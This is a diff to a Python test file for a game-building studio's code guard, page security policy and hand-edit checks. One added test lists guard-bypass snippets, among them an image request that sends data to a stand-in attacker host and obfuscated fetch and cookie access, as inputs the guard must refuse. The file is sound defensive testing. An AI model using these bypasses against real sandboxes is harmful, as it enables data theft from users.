@@ -37,7 +37,7 @@ class TheGuard(unittest.TestCase):
         cases = {
             'fetch("/x")': 'network', 'new XMLHttpRequest()': 'network', 'new WebSocket("x")': 'network', 'import("x")': 'network',
             'eval("1")': 'dynamic code', 'new Function("1")': 'dynamic code', 'setTimeout("x()", 1)': 'dynamic code',
-            'document.cookie': 'outside its canvas', 'window.top.x': 'outside its canvas', 'location.href = "x"': 'outside its canvas',
+            'document.cookie': 'belong to the kit', 'window.top.x': 'belong to the kit', 'location.href = "x"': 'belong to the kit',
             'localStorage.x': 'storage', 'indexedDB.open("x")': 'storage',
             'var r = Math.random();': 'Math.random', 'var t = Date.now();': 'clock', 'new Date()': 'clock', 'performance.now()': 'clock',
             'requestAnimationFrame(f)': 'kit runs the loop', 'setTimeout(function(){}, 5)': 'kit runs the loop', 'setInterval(f, 5)': 'kit runs the loop',
@@ -51,6 +51,21 @@ class TheGuard(unittest.TestCase):
             if why is None:
                 continue
             self.assertTrue(any(why in p and 'line 2' in p for p in got), f'{snippet!r}: {got}')
+
+    def test_the_bypasses_the_reviewer_found_are_refused(self):
+        # review of the free studio, 2026-12-12: each of these got through the first guard
+        bypasses = ['var a = `${fetch(u)}`;', 'var a = `x${eval(q)}y`;', "new Image().src = 'https://evil.example/?d=' + 1;", "window['fe' + 'tch'](u);",
+                    "document['cookie'];", "(function () {}).constructor('return 1')();", 'parent.postMessage(1, "*");', 'self.top.location = 1;',
+                    'x.outerHTML = 1;', 'c.canvas.parentNode.appendChild(y);', "var q = /'/; fetch(u); var z = /'/;", 'window.__studio.hash = function () { return 1; };',
+                    'var s = Studio.run(1);', 'var w = new Worker("x");']
+        for code in bypasses:
+            self.assertTrue(check_code(with_line(code)), code)
+
+    def test_words_that_look_like_the_banned_ones_but_are_the_games_own_are_fine(self):
+        fine = ["var parent = {x: 1}; parent.x = 2;", "var top = 5; top += 1;", "var self = {hp: 3}; self.hp -= 1;", "var screen = 1, spot = 2; var h = spot + screen;",
+                "var s = 'fetch' + `a${1 + 2}b`; var r = /a\\/b/.test(s);", "var a = 4 / 2 / 1; var b = [1, 2].map(function (v) { return v / 2; });"]
+        for code in fine:
+            self.assertEqual(check_code(with_line(code)), [], code)
 
     def test_a_word_inside_a_text_or_a_comment_is_not_code(self):
         code = with_line("var a = 'לחצו fetch כדי לקפוץ'; // eval(Math.random()) in a comment\n/* Date.now() */ var b = \"setTimeout\";")
@@ -79,6 +94,13 @@ class ThePage(unittest.TestCase):
         self.assertNotRegex(page, r'<script[^>]+src=|<link[^>]+href=|@import|https?://')
         self.assertIn('dir="rtl"', page)
         self.assertIn('dir="ltr"', build_page(MINIMAL, title='t', lang='en'))
+
+    def test_the_page_carries_its_own_wall_a_content_security_policy_with_no_network(self):
+        page = build_page(MINIMAL, title='t', lang='en')
+        csp = re.search(r'<meta http-equiv="Content-Security-Policy" content="([^"]+)"', page).group(1)
+        for part in ("default-src 'none'", "connect-src 'none'", "frame-src 'none'", "form-action 'none'", "img-src 'self' data: blob:"):
+            self.assertIn(part, csp)
+        self.assertLess(page.index('Content-Security-Policy'), page.index('<script>'), 'the policy comes before any script')
 
     def test_the_title_is_escaped(self):
         self.assertIn('&lt;b&gt;', build_page(MINIMAL, title='<b>', lang='en'))
@@ -285,10 +307,43 @@ class TheProbeStep(unittest.TestCase):
 
     def test_a_page_edited_by_hand_fails_before_any_browser(self):
         repo = self.repo()
-        repo['index.html'] = repo['index.html'].replace('Tap to play', 'Tap to PLAY')
+        repo['index.html'] = repo['index.html'].replace('Tap to play it now', 'Tap to PLAY it now')
+        self.assertNotEqual(repo['index.html'], self.repo()['index.html'])
         rep = self.run_step(repo, probe=lambda page: self.fail('the probe must not run'))
         self.assertFalse(rep.passed)
         self.assertIn('edited by hand', rep.failures[0].message)
+
+    def test_what_the_platform_adds_to_a_page_is_not_a_hand_edit(self):
+        # review of the free studio, 2026-12-12 (a blocker): the worker's share-preview transform adds og: tags to every build's page
+        from omni_prod.share_preview import ensure_share
+        repo = self.repo()
+        shared = ensure_share(dict(repo))
+        self.assertNotEqual(shared['index.html'], repo['index.html'])
+        rep = self.run_step(shared, probe=lambda page, files=None: {'ok': True, 'findings': [], 'measures': {}})
+        self.assertTrue(rep.passed, [f.message for f in rep.failures])
+
+    def test_a_change_to_the_kit_script_or_the_games_script_is_still_a_hand_edit(self):
+        repo = self.repo()
+        for old, new in (('Tap to play it now', 'Tap to PLAY it now'), ("window.Studio = {", "window.Studio = { hacked: 1, ")):
+            edited = dict(repo, **{'index.html': repo['index.html'].replace(old, new, 1)})
+            self.assertNotEqual(edited['index.html'], repo['index.html'], old)
+            rep = self.run_step(edited, probe=lambda page, files=None: self.fail('the probe must not run'))
+            self.assertFalse(rep.passed, old)
+
+    def test_a_pass_does_not_claim_the_game_scores_and_ends(self):
+        s = B.FreeState(build_id='b')
+        s.request = 'x'
+        repo = {f.path: f.content for f in B._patch(s, ('t', 'en', 'n', MINIMAL))}
+        stage = B.FreeProbeExecutor(lambda page, files=None: {'ok': True, 'findings': [], 'measures': {}})
+        stage.check(repository=repo, spec=None, report=types.SimpleNamespace(passed=True, failures=(), tests_executed=1))
+        row = stage.last_behavior
+        self.assertEqual((row['status'], row['source']), ('PASS', 'game_probe'))
+        self.assertNotIn('scores and ends', row['summary'])
+        self.assertIn('free_probe', row['summary'])
+
+    def test_the_stage_is_the_behaviour_layer_of_the_verification_group(self):
+        from omni_prod.verification_group import layer_id
+        self.assertEqual(layer_id(B.FreeProbeExecutor()), 'BEHAVIOR')
 
     def test_code_the_guard_refuses_fails_before_any_browser(self):
         repo = self.repo()
